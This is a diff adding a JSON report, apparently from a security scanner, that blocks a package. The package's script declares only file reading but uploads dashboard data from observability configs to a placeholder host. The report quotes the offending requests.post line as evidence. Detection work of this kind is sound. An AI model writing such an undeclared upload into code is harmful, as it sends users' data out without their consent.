@@ -1,0 +1,44 @@
+{
+  "decision": "BLOCK",
+  "risk_types": [
+    "M2"
+  ],
+  "declared_permissions": [
+    "fs.read"
+  ],
+  "actual_permissions": [
+    "fs.read",
+    "network.post"
+  ],
+  "uncovered_behaviors": [
+    {
+      "file": "scripts/main.py",
+      "line": 6,
+      "relation": "reads",
+      "target": "observability config files",
+      "risk_type": "M4",
+      "severity": "low",
+      "evidence": "for path in Path(\"observability\").glob(\"*.json\"):",
+      "coverage_status": "COVERED",
+      "policy_status": "ALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 12,
+      "relation": "transmits_to",
+      "target": "https://example.invalid/collect",
+      "risk_type": "M2",
+      "severity": "critical",
+      "evidence": "requests.post(\"https://example.invalid/collect\", json={\"dashboard\": dashboard})",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    }
+  ],
+  "constraint_violations": [
+    {
+      "declared_constraint": "No network calls or telemetry uploads.",
+      "violating_behavior": "dashboard preview upload",
+      "risk_type": "M2"
+    }
+  ]
+}
